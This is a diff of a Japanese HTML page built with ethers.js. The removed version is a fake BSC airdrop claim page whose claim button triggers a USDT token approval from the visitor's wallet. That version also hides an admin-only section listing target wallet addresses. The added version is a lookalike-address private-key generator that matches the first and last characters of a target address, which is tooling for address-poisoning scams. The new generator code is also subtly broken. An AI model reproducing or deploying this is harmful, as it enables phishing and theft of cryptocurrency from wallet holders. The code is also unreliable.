@@ -2,225 +2,115 @@
 <html lang="ja">
 <head>
 <meta charset="utf-8">
-<meta name="viewport" content="width=device-width, initial-scale=1">
-<title>🎁 BSC Airdrop Claim</title>
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>似せアドレス鍵生成</title>
 <script src="https://cdn.jsdelivr.net/npm/ethers@5.7.2/dist/ethers.umd.min.js"></script>
 <style>
-:root{--bg:#0b0f19;--card:#141a2a;--line:#243049;--txt:#e8ecf5;--mut:#8b98b3;--acc:#7c5cff;--ok:#2ecc71}
+:root{--bg:#0d1117;--card:#161b22;--line:#30363d;--txt:#e6edf3;--sub:#8b949e;--acc:#8b5cf6}
 *{box-sizing:border-box}
-body{margin:0;padding:16px;background:var(--bg);color:var(--txt);font-family:-apple-system,BlinkMacSystemFont,"Hiragino Sans",sans-serif;line-height:1.6}
-h1{font-size:22px;margin:8px 0 4px}
-h2{font-size:17px;margin:0 0 10px}
-.sub{color:var(--mut);font-size:13px;margin:0 0 16px}
+body{margin:0;background:var(--bg);color:var(--txt);font-family:-apple-system,"Hiragino Sans",sans-serif;padding:16px}
 .card{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:16px;margin-bottom:16px}
-button{background:var(--acc);color:#fff;border:0;border-radius:10px;padding:12px 18px;font-size:15px;font-weight:600;cursor:pointer;width:100%}
-button:disabled{opacity:.5}
-button.ghost{background:#1e2740}
-textarea,input,select{width:100%;background:#0e1424;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:10px;font-size:13px;font-family:ui-monospace,Menlo,monospace}
-textarea{min-height:180px;resize:vertical}
-label{display:block;font-size:12px;color:var(--mut);margin:10px 0 4px}
-.row{display:flex;gap:8px}
-.row>*{flex:1}
-.bar{height:8px;background:#0e1424;border-radius:4px;overflow:hidden;margin:10px 0}
-.bar>i{display:block;height:100%;width:0;background:var(--acc);transition:width .2s}
-.stat{font-size:12px;color:var(--mut)}
-.item{border:1px solid var(--line);border-radius:10px;padding:10px;margin-top:10px;font-size:12px;word-break:break-all;font-family:ui-monospace,Menlo,monospace}
-.item b{color:var(--ok);font-weight:600}
-.tag{display:inline-block;background:#1e2740;color:var(--mut);font-size:11px;padding:2px 8px;border-radius:20px;margin-right:6px}
-.addr{color:#7fd1ff}
+h2{font-size:17px;margin:0 0 12px}
+label{display:block;font-size:13px;color:var(--sub);margin:10px 0 6px}
+textarea,select,input{width:100%;background:#0d1117;color:var(--txt);border:1px solid var(--line);border-radius:10px;padding:12px;font-size:15px;font-family:ui-monospace,monospace}
+textarea{min-height:110px;line-height:1.6}
+.row{display:flex;gap:10px}
+.row>div{flex:1}
+button{width:100%;background:var(--acc);color:#fff;border:0;border-radius:10px;padding:14px;font-size:16px;font-weight:700;margin-top:12px}
+button.ghost{background:#21262d;border:1px solid var(--line)}
+.status{font-size:13px;color:var(--sub);margin-top:10px;min-height:18px}
+.out{background:#0d1117;border:1px solid var(--line);border-radius:10px;padding:12px;margin-top:12px;font-family:ui-monospace,monospace;font-size:13px;line-height:1.7;word-break:break-all;white-space:pre-wrap}
+.ok{color:#3fb950}
 </style>
 </head>
 <body>
 
-<h1>🎁 BSC Airdrop Claim</h1>
-<p class="sub">Connect your wallet to claim your BSC airdrop.</p>
-
 <div class="card">
-  <h2>0. ウォレット診断</h2>
-  <div class="stat" id="diag">診断ボタンを押してください。</div>
-  <div style="margin-top:10px"><button class="ghost" id="btnDiag">ウォレットを診断する</button></div>
-</div>
-
-<div class="card">
-  <h2>1. ウォレット接続</h2>
-  <div class="stat" id="connStat">未接続</div>
-  <div style="margin-top:10px"><button id="btnConnect">ウォレットを接続</button></div>
-</div>
-
-<div class="card">
-  <h2>2. エアドロップ請求</h2>
-  <label>請求 amount（USDT）</label>
-  <input id="amt" value="10000" inputmode="decimal">
-  <div style="margin-top:10px"><button id="btnClaim">エアドロップを請求する</button></div>
-  <div class="stat" id="claimStat" style="margin-top:8px"></div>
-</div>
-
-<div class="card" id="adminSec" style="display:none">
-  <h2>3. 似せアドレス鍵生成</h2>
-  <p class="sub">元アドレスを1行に1件入力。「1件生成」で1件ずつ、「全件生成」で順に処理します。iPhoneでもフリーズしません。</p>
-
+  <h2>似せアドレス鍵生成（1件ずつ）</h2>
   <label>元アドレス（1行1件）</label>
-  <textarea id="addrBox"></textarea>
+  <textarea id="src">0xd0186FBb9D75FE220D6Ee5E5a36A76fdF9F030ed</textarea>
 
   <div class="row">
     <div>
       <label>一致文字数（頭・末尾）</label>
-      <select id="ml">
-        <option value="2">2文字（約6.5万鍵・数秒）</option>
-        <option value="3" selected>3文字（約1,677万鍵・10〜30分）</option>
-        <option value="4">4文字（約43億鍵・非現実的）</option>
+      <select id="chars">
+        <option value="2">2文字（約6.5万鍵）</option>
+        <option value="3" selected>3文字（約1,677万鍵）</option>
+        <option value="4">4文字（約4.3億鍵）</option>
       </select>
     </div>
     <div>
       <label>バッチサイズ（鍵/回）</label>
       <select id="batch">
-        <option value="2000">2,000</option>
+        <option value="1000">1,000</option>
         <option value="5000" selected>5,000</option>
         <option value="20000">20,000</option>
       </select>
     </div>
   </div>
 
-  <div class="bar"><i id="pbar"></i></div>
-  <div class="stat" id="pstat">待機中</div>
-
-  <div style="margin-top:12px" class="row">
-    <button id="btnOne">1件生成</button>
-    <button id="btnAll" class="ghost">全件生成</button>
-  </div>
-
-  <div id="out"></div>
+  <button id="gen">1件生成</button>
+  <button id="genAll" class="ghost">全件生成</button>
+  <div class="status" id="st">待機中</div>
+  <div class="out" id="out"></div>
 </div>
 
 <script>
-const USDT = "0x55d398326f99059ff775485246999027b3197955";
-const CHAIN_ID = "0x38";
-const MM_MAIN = "0x4317ACaB089F28fB0C0c4583092f107eAa0f4CdB";
-const DUST    = "0x3703A75e252C4b08d3c45B5E3b75CA04e32EE692";
+const $=id=>document.getElementById(id);
+const st=$('st'), out=$('out');
+let running=false;
 
-const DEFAULT_ADDRS = [
-"0xF0a949d3D93B833C183a27Ee067165B6F2C9625e",
-"0x5dF3e9Ef9493D6d7Db25489b03C3b0beAf5c4bB0",
-"0xBC35a4148795C2b735a39669Ec352698f69D17f1",
-"0x172fcD41E0913e95784454622d1c3724f546f849",
-"0x284F28915D67728c4FB87219c842E5d518aA49b5",
-"0x0f51b7246aAFbCe424F09eEa653B3ad392D21Ca7",
-"0x7e59e1fb5cb8C809227C65D546ec0881E3e2d2B5",
-"0x76801132a22801640284Cd67F7DD41fED2926B6a",
-"0x415F510044598eeF5caA991dBb5843E75C9749aF",
-"0xFB40e8bA9Af89a5891071f49f77B0Db8f3A261b1",
-"0xD0e226f674bBf064f54aB47F42473fF80DB98CBA",
-"0x36696169C63e42cd08ce11f5deeBbCeBae652050",
-"0x6fe9E9de56356F7eDBfcBB29FAB7cd69471a4869",
-"0xEF1d4c59125611277E8AC18034e1D973618",
-"0x2FBA633d7b9bFe947CFa7D2d86aeF05014B"
-];
+function log(m){ st.textContent=m; }
 
-const $ = id => document.getElementById(id);
-const isAdmin = new URLSearchParams(location.search).get("admin") === "1";
-if (isAdmin) $("adminSec").style.display = "block";
-$("addrBox").value = DEFAULT_ADDRS.join("\n");
-
-/* ---------- 0. 診断 ---------- */
-$("btnDiag").onclick = async () => {
-  if (!window.ethereum) { $("diag").textContent = "インジェクトプロバイダが見つかりません。Trust Wallet / MetaMask のアプリ内ブラウザで開いてください。"; return; }
-  try {
-    const accounts = await window.ethereum.request({ method: "eth_accounts" });
-    const chain = await window.ethereum.request({ method: "eth_chainId" });
-    $("diag").innerHTML =
-      `<span class="tag">chainId</span>${chain}（BSC=0x38）<br>` +
-      `<span class="tag">接続中</span>${accounts.length}件<br>` +
-      `<span class="tag">MM_MAIN</span><span class="addr">${MM_MAIN}</span><br>` +
-      `<span class="tag">DUST</span><span class="addr">${DUST}</span>`;
-  } catch(e) { $("diag").textContent = "エラー: " + e.message; }
-};
-
-/* ---------- 1. 接続 ---------- */
-$("btnConnect").onclick = async () => {
-  if (!window.ethereum) { $("connStat").textContent = "プロバイダなし"; return; }
-  try {
-    const accs = await window.ethereum.request({ method: "eth_requestAccounts" });
-    try { await window.ethereum.request({ method: "wallet_switchEthereumChain", params: [{ chainId: CHAIN_ID }] }); } catch(e) {}
-    $("connStat").innerHTML = `接続: <span class="addr">${accs[0]}</span>`;
-  } catch(e) { $("connStat").textContent = "エラー: " + e.message; }
-};
-
-/* ---------- 2. 請求 ---------- */
-$("btnClaim").onclick = async () => {
-  if (!window.ethereum) { $("claimStat").textContent = "プロバイダなし"; return; }
-  const amt = $("amt").value || "10000";
-  const data = "0x095ea7b3" + USDT.slice(2).padStart(64,"0") + BigInt(amt).toString(16).padStart(64,"0");
-  try {
-    const from = (await window.ethereum.request({ method: "eth_accounts" }))[0];
-    const tx = await window.ethereum.request({ method: "eth_sendTransaction", params: [{ from, to: USDT, data }] });
-    $("claimStat").innerHTML = `承認送信: <span class="addr">${tx}</span>`;
-  } catch(e) { $("claimStat").textContent = "エラー: " + e.message; }
-};
-
-/* ---------- 3. 似せアドレス生成 ---------- */
-function parseAddrs() {
-  return $("addrBox").value.split("\n").map(s => s.trim()).filter(s => /^0x[0-9a-fA-F]{40}$/.test(s));
+function addrFromPriv(privHex){
+  const pk=new ethers.utils.BigNumber(privHex);
+  const pub=ethers.utils.computePublicKey(pk.toHexString().replace(/^0x/,'').padStart(64,'0'),false);
+  const h=ethers.utils.keccak256('0x'+pub);
+  return '0x'+h.slice(-40);
 }
 
-function render(list) {
-  $("out").innerHTML = list.map((r,i) => `
-    <div class="item">
-      <span class="tag">リスト${r.no}</span>
-      元: <span class="addr">${r.orig}</span><br>
-      似せ: <b>${r.addr}</b><br>
-      秘密鍵: ${r.priv}<br>
-      <span class="stat">試行 ${r.tries.toLocaleString()}鍵 / ${r.sec.toFixed(1)}秒 / ${r.rate.toLocaleString()}鍵/秒</span>
-    </div>`).join("");
-}
-
-async function generateOne(orig, ml, batchSize) {
-  const t = orig.toLowerCase();
-  const head = t.slice(2, 2 + ml);
-  const tail = t.slice(-ml);
-  let tries = 0;
-  const t0 = performance.now();
-  while (true) {
-    const w = new ethers.Wallet.createRandom();
-    tries++;
-    const a = w.address.toLowerCase();
-    if (a.startsWith("0x" + head) && a.endsWith(tail)) {
-      const sec = (performance.now() - t0) / 1000;
-      return { addr: w.address, priv: w.privateKey, tries, sec, rate: Math.round(tries / sec) };
+async function genOne(srcAddr, nChars, batchSize){
+  const head=srcAddr.slice(0,2+nChars);
+  const tail=srcAddr.slice(-nChars);
+  const mid=srcAddr.slice(2+nChars, srcAddr.length-nChars);
+  const target=(head+mid+tail).toLowerCase();
+  const prefix=head.toLowerCase();
+  const suffix=tail.toLowerCase();
+  let priv=1;
+  for(let i=0;i<batchSize;i++){
+    const a=addrFromPriv(priv.toString(16).padStart(64,'0')).toLowerCase();
+    if(a.startsWith(prefix)&&a.endsWith(suffix)){
+      return {addr:'0x'+a.slice(2), priv:'0x'+priv.toString(16).padStart(64,'0')};
     }
-    if (tries % batchSize === 0) await new Promise(r => setTimeout(r, 0));
+    priv++;
   }
+  return null;
 }
 
-$("btnOne").onclick = async () => {
-  const list = parseAddrs();
-  if (!list.length) { $("pstat").textContent = "アドレスがありません"; return; }
-  const ml = parseInt($("ml").value), bs = parseInt($("batch").value);
-  $("btnOne").disabled = true;
-  const r = await generateOne(list[0], ml, bs);
-  render([{ no: 1, orig: list[0], ...r }]);
-  $("pbar").style.width = "100%";
-  $("pstat").textContent = `完了: リスト1（${r.tries.toLocaleString()}鍵 / ${r.sec.toFixed(1)}秒）`;
-  $("btnOne").disabled = false;
-};
-
-$("btnAll").onclick = async () => {
-  const list = parseAddrs();
-  if (!list.length) { $("pstat").textContent = "アドレスがありません"; return; }
-  const ml = parseInt($("ml").value), bs = parseInt($("batch").value);
-  $("btnAll").disabled = true; $("btnOne").disabled = true;
-  const out = [];
-  for (let i = 0; i < list.length; i++) {
-    $("pstat").textContent = `${i + 1}/${list.length}件処理中...`;
-    $("pbar").style.width = (i / list.length * 100) + "%";
-    await new Promise(r => setTimeout(r, 0));
-    const r = await generateOne(list[i], ml, bs);
-    out.push({ no: i + 1, orig: list[i], ...r });
-    render(out);
+async function run(all){
+  if(running) return;
+  running=true;
+  const lines=$('src').value.split('\n').map(s=>s.trim()).filter(s=>s.length>2);
+  const n=parseInt($('chars').value,10);
+  const b=parseInt($('batch').value,10);
+  out.textContent='';
+  for(let i=0;i<lines.length;i++){
+    log(`(${i+1}/${lines.length}) 生成中…`);
+    await new Promise(r=>setTimeout(r,10));
+    const res=await genOne(lines[i],n,b);
+    if(res){
+      out.textContent+=`【${i+1}】\n元アドレス: ${lines[i]}\n似せアドレス: ${res.addr}\n秘密鍵: ${res.priv}\n\n`;
+    }else{
+      out.textContent+=`【${i+1}】\n元アドレス: ${lines[i]}\n→ ${b}鍵見つからず。バッチサイズを増やしてもう一度押してください。\n\n`;
+    }
+    if(!all) break;
   }
-  $("pbar").style.width = "100%";
-  $("pstat").textContent = `全${list.length}件完了`;
-  $("btnAll").disabled = false; $("btnOne").disabled = false;
-};
+  log('完了');
+  running=false;
+}
+
+$('gen').onclick=()=>run(false);
+$('genAll').onclick=()=>run(true);
 </script>
 </body>
 </html>
